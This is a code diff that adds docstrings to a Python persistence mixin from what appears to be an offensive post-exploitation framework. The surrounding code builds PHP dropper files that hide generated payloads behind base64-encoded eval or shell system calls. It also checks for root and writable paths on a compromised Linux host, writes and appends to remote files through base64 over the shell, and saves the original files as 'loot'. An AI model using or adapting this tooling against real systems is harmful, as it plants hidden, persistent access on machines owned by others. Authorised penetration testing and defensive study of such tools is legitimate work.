@@ -32,9 +32,11 @@ class LinuxPersistenceMixin(File):
     """Payload generation, remote file I/O, and loot backup for persistence modules."""
 
     def _opt(self, option) -> str:
+        """Read trimmed option value."""
         return str(option.value if hasattr(option, "value") else option or "").strip()
 
     def _load_payload_module(self, import_path: str):
+        """Import payload module path under ``modules.*`` and sync listener options."""
         normalized = import_path.replace("/", ".").strip(".")
         module_path = f"modules.{normalized}"
         mod = importlib.import_module(module_path)
@@ -52,6 +54,7 @@ class LinuxPersistenceMixin(File):
         return instance
 
     def _generate_payload(self) -> str:
+        """Run configured ``payload_path`` module ``generate()``."""
         path = self._opt(getattr(self, "payload_path", ""))
         if not path:
             raise ProcedureError(FailureType.ConfigurationError, "payload_path is required")
@@ -64,10 +67,12 @@ class LinuxPersistenceMixin(File):
         return generated.strip()
 
     def _target_name(self) -> str:
+        """Persistence embed target label (default PHP)."""
         target = getattr(self, "target", "PHP")
         return self._opt(target) or "PHP"
 
     def _get_embedded_payload(self, encoded: str) -> str:
+        """Wrap generated payload for PHP eval or plain shell ``system``."""
         if self._target_name() == "PHP":
             b64 = base64.b64encode(encoded.encode("utf-8")).decode("ascii")
             return f'eval(base64_decode("{b64}"));'
@@ -75,6 +80,7 @@ class LinuxPersistenceMixin(File):
         return f'system("{escaped}");'
 
     def _php_file_content(self, encoded: str) -> str:
+        """Build dropper PHP file body."""
         embedded = self._get_embedded_payload(encoded)
         return f"<?php {embedded} ?>\n"
 
@@ -86,15 +92,18 @@ class LinuxPersistenceMixin(File):
         return encoded
 
     def _is_writable(self, path: str) -> bool:
+        """Remote ``test -w`` check."""
         quoted = shlex.quote(path)
         output = self.linux_execute(f"test -w {quoted} && echo writable")
         return "writable" in (output or "")
 
     def _is_root(self) -> bool:
+        """Return whether remote UID is 0."""
         output = self.linux_execute("id -u 2>/dev/null")
         return (output or "").strip() == "0"
 
     def _write_remote_file(self, path: str, content: str, mode: str = "0644") -> bool:
+        """Atomic write via mktemp + ``mv`` on the target."""
         normalized = content.replace("\r\n", "\n").replace("\r", "\n")
         payload_b64 = base64.b64encode(normalized.encode("utf-8")).decode("ascii")
         path_q = shlex.quote(path)
@@ -114,6 +123,7 @@ class LinuxPersistenceMixin(File):
         return self.file_exist(path)
 
     def _append_remote_line(self, path: str, line: str) -> bool:
+        """Append one line to a remote file using base64 over shell."""
         line_b64 = base64.b64encode((line.rstrip("\n") + "\n").encode("utf-8")).decode("ascii")
         path_q = shlex.quote(path)
         script = (
@@ -128,6 +138,7 @@ class LinuxPersistenceMixin(File):
         return self.file_exist(path)
 
     def _backup_to_loot(self, remote_path: str, original: str, tag: str) -> Optional[str]:
+        """Save pre-persistence file content under ``output/loot``."""
         ts = int(time.time())
         safe = tag.replace("/", "_").replace(" ", "_")
         rel = os.path.join("loot", f"{safe}_backup_{ts}.txt")
@@ -139,6 +150,7 @@ class LinuxPersistenceMixin(File):
         return None
 
     def _maybe_backup(self, path: str, tag: str) -> None:
+        """Backup remote file when it already exists."""
         if not self.file_exist(path):
             return
         print_status(f"Backing up existing {path}...")
@@ -147,6 +159,7 @@ class LinuxPersistenceMixin(File):
             self._backup_to_loot(path, original, tag)
 
     def _writable_target(self, file_path: str, directory: str) -> bool:
+        """Return whether persistence can write ``file_path`` or its parent dir."""
         if self.file_exist(file_path):
             return self._is_writable(file_path)
         return self._is_writable(directory.rstrip("/") or "/")
